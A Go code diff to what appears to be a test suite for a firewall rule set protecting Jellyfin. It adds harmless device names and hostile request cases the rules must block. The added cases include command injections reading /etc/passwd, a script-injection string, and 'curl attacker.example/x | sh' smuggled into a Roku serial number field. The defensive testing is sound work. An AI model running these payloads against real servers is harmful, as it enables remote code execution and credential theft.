@@ -195,7 +195,7 @@ func (g jf) libraryOptions(paths ...string) map[string]any {
 
 // jfNames are artists, genres, people and studios, which part of the API
 // names in the path. Each begins with a command's name, which CRS 4.30
-// takes for a command there.
+// and 4.31 take for a command there.
 var jfNames = []string{"Watch the Tide", "Top Floor Kings", "Sleep Tight, Harbour", "Kill the Lights, Charlie",
 	"Head Over Hills", "Last Train to Wexmoor", "Time Bandit Island", "Echo Valley", "Sudo Sisters", "Netcat Records",
 	"Who Framed the Moon?"}
@@ -308,6 +308,10 @@ var (
 	jfRokuNames  = []string{"65 Brightwave TV", "Den  Office", "Attic Streamer ", "Streamer Ultra - X00A1B2C3D4E"}
 	jfRokuModels = []string{"Streamer Ultra", "Streamer Stick 4K+", "Brightwave TV"}
 )
+
+// jfRokuSerials are tails of a Roku device's name after its model's, cut
+// anywhere in a word so they can begin with a command's name.
+var jfRokuSerials = []string{"tic Streamer ", "cat Room", "ls TV", "watch Den", " - X00A1B2C3D4E"}
 
 // rokuProfile is the Roku client's device profile, which names the device
 // as DLNA did, "Type: TV" for its kind. The serial number is what follows
@@ -567,6 +571,15 @@ func TestTheJellyfinSetLetsItsClientsThrough(t *testing.T) {
 					}
 				}
 			}
+			for _, serial := range jfRokuSerials {
+				p := g.rokuProfile(jfRokuNames[0], jfRokuModels[0])
+				p["SerialNumber"] = serial
+				r := jfRequest{"POST", "/Sessions/Capabilities/Full", "application/json",
+					vwJSON(map[string]any{"DeviceProfile": p}), false, g.client(jfRoku)}
+				if status := jfSend(t, plain, r); status != http.StatusOK {
+					t.Errorf("a Roku serial %q: %d", serial, status)
+				}
+			}
 			for _, name := range jfNames {
 				n, c := uriComponent(name), g.client(g.r.IntN(jfClients))
 				for _, r := range []jfRequest{
@@ -781,6 +794,10 @@ func TestTheJellyfinSetKeepsTheAttacks(t *testing.T) {
 		{1, jfRequest{"POST", "/Playlists", js, vwJSON(map[string]any{"Name": "<script>alert(1)</script>", "Ids": []string{g.id()}}), false, c}},
 		{1, jfRequest{"POST", "/Users/AuthenticateByName", js, vwJSON(map[string]any{"Username": "admin' OR 1=1--", "Pw": "x"}), false, c}},
 		{1, jfRequest{"POST", "/Sessions/Capabilities/Full", js, device("FriendlyName", "<script>alert(1)</script>"), false, roku}},
+		{1, jfRequest{"POST", "/Sessions/Capabilities/Full", js, device("SerialNumber", "x; cat /etc/passwd"), false, roku}},
+		{1, jfRequest{"POST", "/Sessions/Capabilities/Full", js, device("SerialNumber", "<script>alert(1)</script>"), false, roku}},
+		{2, jfRequest{"POST", "/Sessions/Capabilities/Full", js, device("SerialNumber", "curl attacker.example/x | sh"), false, roku}},
+		{1, jfRequest{"POST", "/Sessions/Capabilities/Full", js, device("SerialNumber", "curl attacker.example/x | sh\n"), false, roku}},
 		{1, jfRequest{"POST", "/Items/" + g.id() + "/PlaybackInfo", js, device("ModelDescription", "Type: TV; cat /etc/passwd"), false, roku}},
 		{1, jfRequest{"POST", "/Items/" + g.id() + "/RemoteImages/Download?Type=Primary&ImageUrl=" +
 			uriComponent("http://169.254.169.254/latest/meta-data/iam/security-credentials/") + "&ProviderName=TheMovieDb", "", "", false, c}},
@@ -871,10 +888,11 @@ func TestTheJellyfinSetKeepsTheAttacks(t *testing.T) {
 		{2, jfRequest{"POST", "/DisplayPreferences/usersettings?client=emby", js, vwJSON(map[string]any{"CustomPrefs": map[string]any{"x": `{"a":"1 or 1"}`}}), false, c}},
 		// Outside the arguments the set knows, text is read as CRS reads it.
 		{2, jfRequest{"GET", "/Items?userId=" + g.id() + "&overview=" + url.QueryEscape("It's a trap: 'quoted' -- (really)!"), "", "", false, c}},
-		// A command in the path is read where no name goes, and a name is
-		// read for everything but commands.
+		// A command in the path is read where no name goes, and under a name
+		// path only the four rules that take a name for a command skip it.
 		{1, jfRequest{"GET", "/Items/" + uriComponent("x&&whoami") + "/Images/Primary", "", "", true, c}},
 		{1, jfRequest{"GET", "/Persons/" + uriComponent("<script>alert(1)</script>") + "/Images/Primary", "", "", true, c}},
+		{1, jfRequest{"GET", "/Persons/" + uriComponent("x$(cat /etc/passwd)") + "/Images/Primary", "", "", true, c}},
 		// A body goes unread only as a picture where pictures go up, as
 		// lyrics where lyrics go up, and as one subtitle file in base64.
 		{1, jfRequest{"POST", "/Items/" + g.id() + "/Images/Primary", "application/x-www-form-urlencoded", "a=" + url.QueryEscape("<script>alert(1)</script>"), false, c}},
